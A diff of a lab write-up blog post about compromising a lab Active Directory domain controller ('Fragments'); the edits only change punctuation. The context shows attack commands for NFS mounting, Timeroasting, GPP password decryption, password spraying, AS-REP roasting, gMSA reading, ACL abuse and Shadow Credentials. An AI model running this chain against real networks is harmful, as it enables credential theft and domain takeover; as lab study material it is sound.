@@ -16,21 +16,21 @@ tags: [active-directory, timeroasting, gpp, as-rep-roasting, gmsa, bloodyad, pro
 - Opera GX saved data (`hack-browser-data`) → internal password-vault JSON → `j.woods` and `d.goggins` (time-restricted).
 - `j.woods` has `userAccountControl: WRITE` over `o.rodrigo` → add `DONT_REQ_PREAUTH`, clear `ACCOUNTDISABLE` → AS-REP roast + crack Olivia.
 - Olivia `ReadGMSAPassword` over `PROD$` → `PROD$` has `logonHours: WRITE` on `d.goggins` → lift the time restriction → `d.goggins` → `ADMINACCS` → `GenericAll` on `shareadmin`.
-- `shareadmin` is in **Protected Users** (NTLM blocked) → pivot to Kerberos (`-k`) via Shadow Creds → add `c.white` to `IIS_IUSRS` (`SeImpersonatePrivilege`). **Final SYSTEM step still in progress — see status note.**
+- `shareadmin` is in **Protected Users** (NTLM blocked) → pivot to Kerberos (`-k`) via Shadow Creds → add `c.white` to `IIS_IUSRS` (`SeImpersonatePrivilege`). **Final SYSTEM step still in progress: see status note.**
 
 ## Setup
 
-A single in-scope host — the Domain Controller — reached over VPN with no credentials. Objective: initial access, then lateral movement and privesc to full domain compromise.
+A single in-scope host: the Domain Controller: reached over VPN with no credentials. Objective: initial access, then lateral movement and privesc to full domain compromise.
 
 ![Fragments lab objective]({{ '/assets/img/fragments/01-setup.png' | relative_url }})
-*One host in scope (`DC01`, 10.0.27.48); get in, then work up to the whole domain. (The lab's internal IP shifts between resets — later screenshots show `10.1.4.64`.)*
+*One host in scope (`DC01`, 10.0.27.48); get in, then work up to the whole domain. (The lab's internal IP shifts between resets: later screenshots show `10.1.4.64`.)*
 
 ## Enumeration
 
-A full Nmap against `DC01.fragments.local` — alongside the usual DC ports, **NFS** (111 / 2049) is exposed.
+A full Nmap against `DC01.fragments.local`: alongside the usual DC ports, **NFS** (111 / 2049) is exposed.
 
 <details markdown="1">
-<summary>Full Nmap scan — DC01</summary>
+<summary>Full Nmap scan: DC01</summary>
 
 ```text
 # Nmap 7.99 scan initiated Wed Nov 25 01:15:10 2026 as: nmap -vvv -p 53,88,111,135,139,389,445,464,593,636,2049,3268,3269,3389,5985,9389,... -4 -Pn -sCV -A -oN nmap-fragments.txt 10.0.27.48
@@ -67,7 +67,7 @@ Host script results:
 ```
 </details>
 
-NFS (port 2049) is open — enumerate the exports with `showmount`.
+NFS (port 2049) is open: enumerate the exports with `showmount`.
 
 ```bash
 showmount -e 10.0.27.48
@@ -88,14 +88,14 @@ sudo mount -t nfs 10.0.27.48:/incidents /tmp/mnt
 
 Two files in the mounted directory.
 
-![ls /tmp/mnt — two IR logs]({{ '/assets/img/fragments/04-incident-files.png' | relative_url }})
+![ls /tmp/mnt: two IR logs]({{ '/assets/img/fragments/04-incident-files.png' | relative_url }})
 
 These are incident-response logs:
 
 <details markdown="1">
 <summary>IR_20260122_ACC.log</summary>
 
-A user account attribute was accidentally modified, breaking the account — hinting at a misconfiguration such as a missing pre-auth requirement or a plaintext password in a description field.
+A user account attribute was accidentally modified, breaking the account: hinting at a misconfiguration such as a missing pre-auth requirement or a plaintext password in a description field.
 
 ![IR_20260122_ACC.log]({{ '/assets/img/fragments/05-ir-acc-log.png' | relative_url }})
 </details>
@@ -108,7 +108,7 @@ A Windows Defender detection on workstation `FRG0310` (a machine account): unusu
 ![IR_20260202_FRG0310.log]({{ '/assets/img/fragments/06-ir-frg-log.png' | relative_url }})
 </details>
 
-Enumerating SMB — build a hosts file:
+Enumerating SMB: build a hosts file:
 
 ```bash
 nxc smb 10.0.27.48 --generate-hosts-file host-fragments
@@ -122,7 +122,7 @@ No credentials were provided, so test for null and guest login.
 
 Null login works and the guest account is disabled. Null can authenticate but can't enumerate shares.
 
-![null can't enumerate shares — STATUS_ACCESS_DENIED]({{ '/assets/img/fragments/09-null-shares.png' | relative_url }})
+![null can't enumerate shares: STATUS_ACCESS_DENIED]({{ '/assets/img/fragments/09-null-shares.png' | relative_url }})
 
 The IR logs also referenced a machine account, `FRG0310$`. Trying its name as a password is a dead end:
 
@@ -130,7 +130,7 @@ The IR logs also referenced a machine account, `FRG0310$`. Trying its name as a 
 
 A UDP scan to check for SNMP or anything else interesting:
 
-![UDP scan — 123/udp open]({{ '/assets/img/fragments/11-udp-scan.png' | relative_url }})
+![UDP scan: 123/udp open]({{ '/assets/img/fragments/11-udp-scan.png' | relative_url }})
 
 Port `123/UDP` is open → **Timeroasting**.
 
@@ -166,7 +166,7 @@ Enumerating shares gives only default read on `IPC$`, `NETLOGON` and `SYSVOL`.
 
 ## Access as `c.white`
 
-I habitually run NetExec's `gpp_password` — it searches SYSVOL for Group Policy Preferences passwords and decrypts them. This time it hit.
+I habitually run NetExec's `gpp_password`: it searches SYSVOL for Group Policy Preferences passwords and decrypts them. This time it hit.
 
 ```bash
 nxc smb 10.0.27.48 -u 'FRG0310$' -p '[redacted]' -M gpp_password
@@ -192,7 +192,7 @@ nxc smb 10.0.27.48 -u 'FRG0310$' -p '[redacted]' --users
 nxc smb 10.0.27.48 -u users.txt -p '[redacted]' --smb-timeout 30
 ```
 
-![spray hit — c.white]({{ '/assets/img/fragments/20-spray-cwhite.png' | relative_url }})
+![spray hit: c.white]({{ '/assets/img/fragments/20-spray-cwhite.png' | relative_url }})
 
 The password belongs to `c.white`. Enumerate shares as that user:
 
@@ -232,7 +232,7 @@ Enumerating for privesc / lateral movement, I checked `Program Files`:
 
 ![ls Program Files (x86)]({{ '/assets/img/fragments/28-progfiles-x86.png' | relative_url }})
 
-Going through the profile I found an **Opera GX Stable** directory — likely saved logins.
+Going through the profile I found an **Opera GX Stable** directory: likely saved logins.
 
 ![Opera GX Stable directory]({{ '/assets/img/fragments/29-operagx-dir.png' | relative_url }})
 
@@ -298,7 +298,7 @@ Decoding the Base64 reveals an internal "password vault" JSON with two users, `j
 
 Enumerate SMB with the two new users. Nothing new in shares for `j.woods`:
 
-![j.woods SMB — nothing new]({{ '/assets/img/fragments/35-jwoods-smb.png' | relative_url }})
+![j.woods SMB: nothing new]({{ '/assets/img/fragments/35-jwoods-smb.png' | relative_url }})
 
 `d.goggins` fails with `STATUS_INVALID_LOGON_HOURS`:
 
@@ -310,12 +310,12 @@ Enumerate SMB with the two new users. Nothing new in shares for `j.woods`:
 
 BloodHound for `j.woods` shows no obvious escalation path:
 
-![j.woods — no BloodHound path]({{ '/assets/img/fragments/37-jwoods-bh.png' | relative_url }})
+![j.woods: no BloodHound path]({{ '/assets/img/fragments/37-jwoods-bh.png' | relative_url }})
 
 ## UAC attribute abuse → AS-REP roast Olivia
 
 <div class="callout" markdown="1">
-When BloodHound shows no path, pivot to **bloodyAD** — it dumps raw, granular write permissions straight from the ACL (e.g. attribute-level `userAccountControl` / `logonHours` writes) that BloodHound's pre-defined edges can miss.
+When BloodHound shows no path, pivot to **bloodyAD**: it dumps raw, granular write permissions straight from the ACL (e.g. attribute-level `userAccountControl` / `logonHours` writes) that BloodHound's pre-defined edges can miss.
 </div>
 
 `bloodyAD ... get writable` shows `j.woods` has `WRITE` over Olivia Rodrigo. The `--detail` view shows exactly `userAccountControl: WRITE`:
@@ -324,7 +324,7 @@ When BloodHound shows no path, pivot to **bloodyAD** — it dumps raw, granular 
 bloodyAD --host dc01.fragments.local -d fragments.local -u 'j.woods' -p '[redacted]' get writable --detail
 ```
 
-![bloodyAD get writable --detail — userAccountControl WRITE over o.rodrigo]({{ '/assets/img/fragments/39-bloodyad-detail.png' | relative_url }})
+![bloodyAD get writable --detail: userAccountControl WRITE over o.rodrigo]({{ '/assets/img/fragments/39-bloodyad-detail.png' | relative_url }})
 
 Tie this back to `IR_20260122_ACC.log` ("I may have messed up one of the account attributes"). The admin likely broke Olivia's `userAccountControl`. With write access, add `DONT_REQ_PREAUTH` to make her AS-REP-roastable:
 
@@ -340,9 +340,9 @@ AS-REP roast with `impacket-GetNPUsers`:
 impacket-GetNPUsers fragments.local/o.rodrigo -dc-ip 10.0.27.48 -no-pass
 ```
 
-It errors with `KDC_ERR_CLIENT_REVOKED` — the account is also disabled.
+It errors with `KDC_ERR_CLIENT_REVOKED`: the account is also disabled.
 
-![GetNPUsers — KDC_ERR_CLIENT_REVOKED]({{ '/assets/img/fragments/41-asrep-revoked.png' | relative_url }})
+![GetNPUsers: KDC_ERR_CLIENT_REVOKED]({{ '/assets/img/fragments/41-asrep-revoked.png' | relative_url }})
 
 Check Olivia's UAC flags:
 
@@ -350,7 +350,7 @@ Check Olivia's UAC flags:
 bloodyAD --host dc01.fragments.local -d fragments.local -u 'j.woods' -p '[redacted]' get object 'o.rodrigo' --attr userAccountControl
 ```
 
-![o.rodrigo UAC — ACCOUNTDISABLE set]({{ '/assets/img/fragments/42-uac-attr.png' | relative_url }})
+![o.rodrigo UAC: ACCOUNTDISABLE set]({{ '/assets/img/fragments/42-uac-attr.png' | relative_url }})
 
 `ACCOUNTDISABLE` is set, so clear it:
 
@@ -362,7 +362,7 @@ bloodyAD --host dc01.fragments.local -d fragments.local -u 'j.woods' -p '[redact
 
 Re-run `GetNPUsers` and we get the AS-REP hash:
 
-![GetNPUsers — AS-REP hash]({{ '/assets/img/fragments/44-asrep-hash.png' | relative_url }})
+![GetNPUsers: AS-REP hash]({{ '/assets/img/fragments/44-asrep-hash.png' | relative_url }})
 
 Crack it with John:
 
@@ -372,7 +372,7 @@ Crack it with John:
 
 BloodHound shows Olivia has `ReadGMSAPassword` over `PROD$`:
 
-![BloodHound — o.rodrigo ReadGMSAPassword over PROD$]({{ '/assets/img/fragments/46-bh-gmsa.png' | relative_url }})
+![BloodHound: o.rodrigo ReadGMSAPassword over PROD$]({{ '/assets/img/fragments/46-bh-gmsa.png' | relative_url }})
 
 Read the gMSA password with NetExec's `--gmsa`:
 
@@ -380,11 +380,11 @@ Read the gMSA password with NetExec's `--gmsa`:
 nxc ldap dc01.fragments.local -u o.rodrigo -p '[redacted]' --gmsa
 ```
 
-![nxc --gmsa — PROD$ NTLM]({{ '/assets/img/fragments/47-gmsa-dump.png' | relative_url }})
+![nxc --gmsa: PROD$ NTLM]({{ '/assets/img/fragments/47-gmsa-dump.png' | relative_url }})
 
 `PROD$` itself has no interesting BloodHound edges:
 
-![PROD$ — no interesting control]({{ '/assets/img/fragments/48-prod-bh.png' | relative_url }})
+![PROD$: no interesting control]({{ '/assets/img/fragments/48-prod-bh.png' | relative_url }})
 
 But its raw writable ACL (`bloodyAD ... get writable --detail`) includes `logonHours: WRITE` on `d.goggins`:
 
@@ -436,7 +436,7 @@ bloodyAD --host dc01.fragments.local -d fragments.local -u 'd.goggins' -p '[reda
 
 `GenericAll` allows Targeted Kerberoasting and ForceChangePassword:
 
-- **Targeted Kerberoasting** — got a TGS hash but couldn't crack it:
+- **Targeted Kerberoasting**: got a TGS hash but couldn't crack it:
 
   ```bash
   python /opt/targetedKerberoast/targetedKerberoast.py -d fragments.local -u d.goggins -p '[redacted]' -v
@@ -444,7 +444,7 @@ bloodyAD --host dc01.fragments.local -d fragments.local -u 'd.goggins' -p '[reda
 
   ![targeted kerberoast]({{ '/assets/img/fragments/54-targetedkerb.png' | relative_url }})
 
-- **ForceChangePassword** — set a new password on `shareadmin`:
+- **ForceChangePassword**: set a new password on `shareadmin`:
 
   ```bash
   bloodyAD --host dc01.fragments.local -d fragments.local -u 'd.goggins' -p '[redacted]' set password SHAREDADMIN '[redacted]'
@@ -454,15 +454,15 @@ bloodyAD --host dc01.fragments.local -d fragments.local -u 'd.goggins' -p '[reda
 
 `shareadmin` has ~50 outbound object controls:
 
-![shareadmin — 50 outbound controls]({{ '/assets/img/fragments/56-sharedadmin-outbound.png' | relative_url }})
+![shareadmin: 50 outbound controls]({{ '/assets/img/fragments/56-sharedadmin-outbound.png' | relative_url }})
 
-The most interesting is `IIS_IUSRS` — that group holds `SeImpersonatePrivilege` by default:
+The most interesting is `IIS_IUSRS`: that group holds `SeImpersonatePrivilege` by default:
 
 ![GenericAll over IIS_IUSRS]({{ '/assets/img/fragments/57-iis-iusrs.png' | relative_url }})
 
 ## Protected Users bypass (Shadow Credentials)
 
-Adding `c.white` to `IIS_IUSRS` failed via both `bloodyAD` (CredSSP / default creds) and `net rpc` (NTLM) — each returned `NT_STATUS_ACCOUNT_RESTRICTION`. BloodHound shows `shareadmin` is in **Protected Users**.
+Adding `c.white` to `IIS_IUSRS` failed via both `bloodyAD` (CredSSP / default creds) and `net rpc` (NTLM): each returned `NT_STATUS_ACCOUNT_RESTRICTION`. BloodHound shows `shareadmin` is in **Protected Users**.
 
 ![shareadmin in Protected Users]({{ '/assets/img/fragments/60-protected-users.png' | relative_url }})
 
@@ -482,16 +482,16 @@ bloodyAD --host dc01.fragments.local -d fragments.local -k add groupMember 'IIS_
 
 `c.white` now holds `SeImpersonatePrivilege`:
 
-![c.white whoami /priv — SeImpersonatePrivilege]({{ '/assets/img/fragments/63-seimpersonate.png' | relative_url }})
+![c.white whoami /priv: SeImpersonatePrivilege]({{ '/assets/img/fragments/63-seimpersonate.png' | relative_url }})
 
 The planned potato step was caught by Defender (the binary wouldn't even run):
 
 ![SigmaPotato / sc.exe blocked by Defender]({{ '/assets/img/fragments/64-sigmapotato-blocked.png' | relative_url }})
 
-> **Status: in progress.** This box isn't finished — the final `SeImpersonate` → SYSTEM step needs an AV-evasion pass. I'll update the writeup once it's rooted.
+> **Status: in progress.** This box isn't finished: the final `SeImpersonate` → SYSTEM step needs an AV-evasion pass. I'll update the writeup once it's rooted.
 
 ## Takeaways
 
 - Exposed NFS exports are an easy unauthenticated recon win, and IR-log "clues" in labs usually map to a real misconfig.
 - `bloodyAD`'s `get writable --detail` surfaces granular, attribute-level ACLs (`userAccountControl`, `logonHours`) that BloodHound's pre-defined edges miss.
-- Protected Users blocks NTLM — pivot to Kerberos (`-k`) rather than fighting it.
+- Protected Users blocks NTLM: pivot to Kerberos (`-k`) rather than fighting it.
